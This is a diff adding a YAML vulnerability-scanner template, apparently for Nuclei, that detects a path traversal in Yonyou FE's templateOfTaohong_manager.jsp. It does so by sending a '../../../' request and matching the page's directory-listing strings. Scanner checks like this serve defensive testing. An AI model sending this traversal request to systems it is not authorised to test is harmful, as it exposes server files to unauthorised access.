@@ -1,0 +1,24 @@
+id: yonyou-fe-directory-traversal
+info:
+  name: FE collaborative Office templateOfTaohong_manager.jsp - Path Traversal
+  severity: medium
+  tags:
+  - yonyou
+  - fe
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/system/mediafile/templateOfTaohong_manager.jsp?path=/../../../'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - window.location="templateOfTaohong_manager.jsp?path="
+    - "var next=window.confirm(\"\u786E\u5B9A\u5220\u9664\u6587\u4EF6\u5417\uFF1F\");"
+  - type: status
+    status:
+    - 200
